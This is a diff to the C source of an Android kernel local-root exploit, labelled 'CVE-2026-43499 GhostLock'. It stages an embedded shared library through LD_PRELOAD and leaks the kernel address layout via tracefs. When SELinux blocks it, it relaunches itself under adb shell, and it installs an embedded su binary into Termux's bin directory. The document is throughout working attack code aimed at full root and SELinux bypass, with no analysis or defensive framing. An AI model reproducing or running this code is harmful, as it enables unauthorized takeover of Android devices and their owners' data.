@@ -25,8 +25,7 @@
 
 extern const unsigned char jerblob_start[], jerblob_end[];
 extern const unsigned char su_blob_start[], su_blob_end[];
-#define SO_PATH "/data/local/tmp/core_stage_v3.so"
-#define LOG_PATH "/data/local/tmp/core_stage_v3.log"
+#define STAGE_DIR_FALLBACK "/data/local/tmp"
 #define TARGET_COMM "xpl_target"
 #define FULL_CAPS_HEX "000001ffffffffff"
 #define ORACLE_CTL_FIELD 0x3b66d90ULL
@@ -42,6 +41,11 @@ static char g_log[1<<20];
 static volatile pid_t g_vpid;
 static uint64_t g_prot_old;
 static uint32_t g_installd_sid;
+static char g_work[256];
+static char g_so[320];
+static char g_logp[320];
+static char g_loader[320];
+static int g_use_loader;
 
 struct vmsg {
   int r1,e1,r2,e2,r3,e3,uid,euid,gid,egid;
@@ -99,12 +103,41 @@ static void child_state(pid_t pid, volatile struct shared_state *sh){
   printf("\n");
 }
 
+static int dir_writable_path(const char *d){ return d && d[0] && access(d,W_OK)==0; }
+static int copy_plain_file(const char *src,const char *dst,mode_t mode){
+  int in=open(src,O_RDONLY|O_CLOEXEC); if(in<0) return 0;
+  int out=open(dst,O_WRONLY|O_CREAT|O_TRUNC|O_CLOEXEC,mode); if(out<0){ close(in); return 0; }
+  char buf[65536]; int ok=1;
+  for(;;){ ssize_t r=read(in,buf,sizeof buf); if(r<0&&errno==EINTR) continue; if(r<0){ok=0;break;} if(r==0) break; ssize_t off=0; while(off<r){ ssize_t w=write(out,buf+off,(size_t)(r-off)); if(w<0&&errno==EINTR) continue; if(w<=0){ok=0;break;} off+=w; } if(!ok) break; }
+  close(in); close(out); fchmod(out,mode); return ok;
+}
+static void init_workdir(void){
+  char exe[600]={0}, exedir[600]={0};
+  ssize_t n=readlink("/proc/self/exe",exe,sizeof(exe)-1);
+  if(n>0){ exe[n]=0; char *s=strrchr(exe,'/'); if(s){ *s=0; strncpy(exedir,exe,sizeof(exedir)-1); } }
+  char cwd[600]={0}; if(!getcwd(cwd,sizeof(cwd))) cwd[0]=0;
+  const char *cand[5]={exedir,getenv("TMPDIR"),getenv("HOME"),cwd,STAGE_DIR_FALLBACK};
+  for(int i=0;i<5;i++){ if(dir_writable_path(cand[i])){ strncpy(g_work,cand[i],sizeof(g_work)-1); break; } }
+  if(!g_work[0]) strncpy(g_work,STAGE_DIR_FALLBACK,sizeof(g_work)-1);
+  size_t l=strlen(g_work); while(l>1 && g_work[l-1]=='/') g_work[--l]=0;
+  snprintf(g_so,sizeof(g_so),"%s/stage_core.so",g_work);
+  snprintf(g_logp,sizeof(g_logp),"%s/stage_core.log",g_work);
+  snprintf(g_loader,sizeof(g_loader),"%s/stage_loader",g_work);
+  setenv("TMPDIR",g_work,1);
+  g_use_loader = strcmp(g_work,STAGE_DIR_FALLBACK)!=0;
+  if(g_use_loader){
+    struct stat st;
+    if(!(stat(g_loader,&st)==0 && st.st_size>4096)){
+      if(!copy_plain_file("/system/bin/toybox",g_loader,0755)) g_use_loader=0;
+    }
+  }
+}
 static void ensure_core(void){
   size_t sz=(size_t)(jerblob_end-jerblob_start); struct stat st;
-  if(stat(SO_PATH,&st)==0 && (size_t)st.st_size==sz) return;
-  int sf=open(SO_PATH,O_WRONLY|O_CREAT|O_TRUNC,0644); if(sf<0) return;
+  if(stat(g_so,&st)==0 && (size_t)st.st_size==sz) return;
+  int sf=open(g_so,O_WRONLY|O_CREAT|O_TRUNC,0644); if(sf<0) return;
   const unsigned char *p=jerblob_start; size_t left=sz;
-  while(left){ ssize_t w=write(sf,p,left); if(w<=0) break; p+=w; left-=w; } close(sf); chmod(SO_PATH,0644);
+  while(left){ ssize_t w=write(sf,p,left); if(w<=0) break; p+=w; left-=w; } close(sf); chmod(g_so,0644);
 }
 static int read_comm(pid_t pid,char *out,int n){ char p[64]; snprintf(p,sizeof p,"/proc/%d/comm",(int)pid); int f=open(p,O_RDONLY); if(f<0) return 0; ssize_t r=read(f,out,n-1); close(f); if(r<=0) return 0; out[r]=0; char *nl=strchr(out,'\n'); if(nl) *nl=0; return 1; }
 static int read_field(pid_t pid,const char *key,int *out){ char p[64]; snprintf(p,sizeof p,"/proc/%d/status",(int)pid); int f=open(p,O_RDONLY); if(f<0) return 0; char b[4096]; ssize_t r=read(f,b,sizeof(b)-1); close(f); if(r<=0) return 0; b[r]=0; char *s=strstr(b,key); if(!s) return 0; s+=strlen(key); while(*s==' '||*s=='\t') s++; *out=atoi(s); return 1; }
@@ -127,19 +160,19 @@ static void cleanup_orphans(void){
 static int op(char **envs,int n){
   ensure_core();
   for(int attempt=0; attempt<12; attempt++){
-    int lf=open(LOG_PATH,O_WRONLY|O_CREAT|O_TRUNC,0666);
+    int lf=open(g_logp,O_WRONLY|O_CREAT|O_TRUNC,0666);
     pid_t c=fork();
     if(c==0){
       if(lf>=0){ dup2(lf,1); dup2(lf,2); if(lf>2) close(lf); }
       int dn=open("/dev/null",O_RDONLY); if(dn>=0){ dup2(dn,0); if(dn>2) close(dn); }
-      setenv("LD_PRELOAD",SO_PATH,1); setenv("EXP_LOG","1",1); setenv("EXPLOIT_ATTEMPTS","1",1);
+      setenv("LD_PRELOAD",g_so,1); setenv("EXP_LOG","1",1); setenv("EXPLOIT_ATTEMPTS","1",1); setenv("TMPDIR",g_work,1);
       setenv("JER_NO_TGKILL","1",1); setenv("JER_IGNORE_POISON","1",1); setenv("JER_SLOTWRITE","1",1); setenv("JER_SLOT_ONLY","1",1);
       for(int i=0;i<n;i+=2) setenv(envs[i],envs[i+1],1);
-      execl("/system/bin/true","true",(char*)0); _exit(127);
+      execl(g_use_loader?g_loader:"/system/bin/true","true",(char*)0); _exit(127);
     }
     if(lf>=0) close(lf);
     int st=0; waitpid(c,&st,0);
-    int f=open(LOG_PATH,O_RDONLY); ssize_t r=0; if(f>=0){ r=read(f,g_log,sizeof(g_log)-1); close(f);} if(r<0) r=0; g_log[r]=0;
+    int f=open(g_logp,O_RDONLY); ssize_t r=0; if(f>=0){ r=read(f,g_log,sizeof(g_log)-1); close(f);} if(r<0) r=0; g_log[r]=0;
     char *p=strstr(g_log,"slide-kaslr-ok"); if(p){ char *b=strstr(p,"base="); if(b && g_base==0) g_base=strtoull(b+5,0,16); }
     int ok = strstr(g_log,"JER-SLOTWRITE") && strstr(g_log,"main: exploit chain complete") && strstr(g_log,"exploit completed");
     cleanup_orphans();
@@ -243,19 +276,19 @@ static int write_exact_sid(uint64_t sec,uint32_t sid,uint32_t orig_osid,uint32_t
 static int op_helper(char **envs,int n){
   ensure_core();
   for(int attempt=0; attempt<3; attempt++){
-    int lf=open(LOG_PATH,O_WRONLY|O_CREAT|O_TRUNC,0666);
+    int lf=open(g_logp,O_WRONLY|O_CREAT|O_TRUNC,0666);
     pid_t c=fork();
     if(c==0){
       if(lf>=0){ dup2(lf,1); dup2(lf,2); if(lf>2) close(lf); }
       int dn=open("/dev/null",O_RDONLY); if(dn>=0){ dup2(dn,0); if(dn>2) close(dn); }
-      setenv("LD_PRELOAD",SO_PATH,1); setenv("EXP_LOG","1",1); setenv("EXPLOIT_ATTEMPTS","1",1);
+      setenv("LD_PRELOAD",g_so,1); setenv("EXP_LOG","1",1); setenv("EXPLOIT_ATTEMPTS","1",1); setenv("TMPDIR",g_work,1);
       setenv("JER_IGNORE_POISON","1",1); setenv("JER_HVC_HELPER","1",1); setenv("JER_HVC_RESTORE_FOPS","1",1);
       for(int i=0;i<n;i+=2) setenv(envs[i],envs[i+1],1);
-      execl("/system/bin/true","true",(char*)0); _exit(127);
+      execl(g_use_loader?g_loader:"/system/bin/true","true",(char*)0); _exit(127);
     }
     if(lf>=0) close(lf);
     int st=0; waitpid(c,&st,0);
-    int f=open(LOG_PATH,O_RDONLY); ssize_t r=0; if(f>=0){ r=read(f,g_log,sizeof(g_log)-1); close(f);} if(r<0) r=0; g_log[r]=0;
+    int f=open(g_logp,O_RDONLY); ssize_t r=0; if(f>=0){ r=read(f,g_log,sizeof(g_log)-1); close(f);} if(r<0) r=0; g_log[r]=0;
     char *p=strstr(g_log,"slide-kaslr-ok"); if(p){ char *b=strstr(p,"base="); if(b && g_base==0) g_base=strtoull(b+5,0,16); }
     int ok = strstr(g_log,"exploit completed") != 0;
     cleanup_orphans();
@@ -291,9 +324,36 @@ static int find_installd_pid(void){
 
 int main(void){
   setbuf(stdout,0);
+  init_workdir();
   printf("============================================\n");
   printf(" CVE-2026-43499 GhostLock - JER-AN20 full root (CAPEFF + SELinux sid)\n");
   printf("============================================\n");
+  {
+    char cwb[128]={0};
+    int cf=open("/proc/self/attr/current",O_RDONLY|O_CLOEXEC);
+    if(cf>=0){ ssize_t cr=read(cf,cwb,sizeof(cwb)-1); close(cf); if(cr>0){ char *q=strchr(cwb,'\n'); if(q)*q=0; } }
+    int tf=open("/sys/kernel/tracing/tracing_on",O_WRONLY|O_CLOEXEC);
+    int te=tf<0?errno:0;
+    if(tf>=0){ if(write(tf,"1",1)!=1) te=errno; close(tf); }
+    if(te){
+      printf("[-] kernel tracing access denied (errno=%d), uid=%d context=%s\n",te,(int)getuid(),cwb);
+      printf("[*] Termux runs as untrusted_app in its own mount/SELinux sandbox; tracefs KASLR leak needs shell domain.\n");
+      if(getuid()>=10000){
+        int have_adb=(system("adb get-state >/dev/null 2>&1")==0);
+        if(have_adb){
+          char exe[600]={0}; ssize_t n=readlink("/proc/self/exe",exe,sizeof(exe)-1); if(n>0) exe[n]=0;
+          printf("[*] local adb device detected; relaunching under adb shell...\n");
+          char cmd[1800];
+          snprintf(cmd,sizeof cmd,"adb push '%s' /data/local/tmp/nova7p-root-full >/dev/null && adb shell 'chmod 755 /data/local/tmp/nova7p-root-full' && exec adb shell /data/local/tmp/nova7p-root-full",exe);
+          execl("/system/bin/sh","sh","-c",cmd,(char*)0);
+        }
+        printf("[*] Direct Termux execution is blocked by SELinux; run via adb shell once per boot.\n");
+        printf("[*] PC: adb push nova7p-root-full /data/local/tmp/ && adb shell /data/local/tmp/nova7p-root-full\n");
+        printf("[*] On-device: enable Wireless debugging, pkg install android-tools, pair/connect adb, then rerun this binary.\n");
+      }
+      return 1;
+    }
+  }
 
   printf("[*] preparing kernel tracing...\n");
   wrfile("/sys/kernel/tracing/events/sched/sched_blocked_reason/enable","1");
@@ -397,6 +457,20 @@ int main(void){
       fchmod(lf,0755); close(lf);
     }
     if(!local_ok) m->pty_setup_errno=errno?errno:1;
+    {
+      const char *tp="/data/data/com.termux/files/usr/bin";
+      struct stat tst;
+      if(stat(tp,&tst)==0 && S_ISDIR(tst.st_mode)){
+        char tdst[300]; snprintf(tdst,sizeof tdst,"%s/su",tp);
+        int tf=open(tdst,O_WRONLY|O_CREAT|O_TRUNC|O_CLOEXEC,0755);
+        if(tf>=0){
+          const unsigned char *p=su_blob_start; size_t left=su_size; int tok=1;
+          while(left){ ssize_t w=write(tf,p,left); if(w<0&&errno==EINTR) continue; if(w<=0){ tok=0; break;} p+=w; left-=(size_t)w; }
+          fchmod(tf,0755); int co=fchown(tf,tst.st_uid,tst.st_gid); (void)co; close(tf);
+          if(!tok) m->pty_setup_errno=errno?errno:4;
+        }
+      }
+    }
     int adbd=-1; DIR *pd=opendir("/proc");
     if(pd){ struct dirent *de; while((de=readdir(pd))){ if(de->d_name[0]<'1'||de->d_name[0]>'9') continue; char cp[64],cn[32]={0}; snprintf(cp,sizeof cp,"/proc/%s/comm",de->d_name); int cf=open(cp,O_RDONLY|O_CLOEXEC); if(cf<0) continue; ssize_t rn=read(cf,cn,sizeof(cn)-1); close(cf); if(rn>0){ char *nl=strchr(cn,'\n'); if(nl)*nl=0; if(!strcmp(cn,"adbd")){ adbd=atoi(de->d_name); break; } } } closedir(pd); }
     if(adbd>0){
